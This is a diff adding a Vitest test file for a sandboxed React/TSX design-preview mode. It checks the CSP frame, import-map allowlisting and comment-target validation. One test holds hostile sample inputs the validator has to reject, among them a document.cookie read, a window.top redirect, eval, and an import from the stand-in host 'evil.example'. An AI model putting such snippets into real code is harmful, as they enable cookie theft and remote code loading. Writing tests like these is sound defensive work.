@@ -1,0 +1,81 @@
+import { describe, expect, it } from "vitest";
+import {
+  buildOpenSandboxImportMap,
+  renderOpenSandboxFrameHtml,
+  validateAndCompileOpenSandboxCode,
+} from "@/design/sandbox/open-sandbox";
+import { resolveDesignTokens } from "@/design/tokens";
+import { designCommentTargetSchema } from "@/lib/schemas/design";
+
+describe("Open Sandbox mode compilation, security & rendering", () => {
+  it("compiles valid React TSX and renders an isolated CSP frame without unsafe-eval", () => {
+    const tsx = `
+      import React, { useState } from "react";
+      import * as THREE from "three";
+      export default function SceneDemo() {
+        const [count, setCount] = useState(0);
+        return (
+          <main data-version={THREE.REVISION}>
+            <h1>3D Interactive Studio</h1>
+            <button type="button" onClick={() => setCount(c => c + 1)}>Klik {count}</button>
+          </main>
+        );
+      }
+    `;
+    const compiled = validateAndCompileOpenSandboxCode(tsx);
+    expect(compiled.ok).toBe(true);
+    if (!compiled.ok) return;
+
+    const tokens = resolveDesignTokens(null, null, "custom");
+    const rendered = renderOpenSandboxFrameHtml({
+      compiledJs: compiled.compiledJs,
+      tokens,
+      platform: "web",
+      sandboxDependencies: { three: "0.170.0" },
+    });
+
+    expect(rendered.html).toContain('data-vk-sandbox-mode="open_sandbox"');
+    expect(rendered.html).toContain('<div id="vk-sandbox-root"></div>');
+    expect(rendered.html).toContain("https://esm.sh/three@0.170.0");
+    expect(rendered.html).not.toContain("unsafe-eval");
+    expect(rendered.html).toContain("script-src 'nonce-");
+  });
+
+  it("blocks dangerous globals, eval, and non-allowlisted external CDN imports", () => {
+    expect(
+      validateAndCompileOpenSandboxCode(
+        'export default function Bad(){ const x = document.cookie; return <div>{x}</div>; }',
+      ).ok,
+    ).toBe(false);
+    expect(
+      validateAndCompileOpenSandboxCode(
+        'export default function Bad(){ window.top.location = "/"; return <div />; }',
+      ).ok,
+    ).toBe(false);
+    expect(
+      validateAndCompileOpenSandboxCode(
+        'export default function Bad(){ return <div>{eval("1+1")}</div>; }',
+      ).ok,
+    ).toBe(false);
+    expect(
+      validateAndCompileOpenSandboxCode(
+        'import evil from "https://evil.example/mod.js"; export default function Bad(){ return <div>{String(evil)}</div>; }',
+      ).ok,
+    ).toBe(false);
+  });
+
+  it("builds safe import maps and validates sbN comment targets", () => {
+    const map = buildOpenSandboxImportMap({
+      three: "0.170.0",
+      recharts: "2.15.0",
+      "../bad": "1.0.0",
+    });
+    expect(map.imports.three).toBe("https://esm.sh/three@0.170.0");
+    expect(map.imports.recharts).toContain("https://esm.sh/recharts@2.15.0?deps=react@19");
+    expect(map.imports["../bad"]).toBeUndefined();
+
+    expect(
+      designCommentTargetSchema.safeParse({ vk_id: "sb12", tag: "section" }).success,
+    ).toBe(true);
+  });
+});
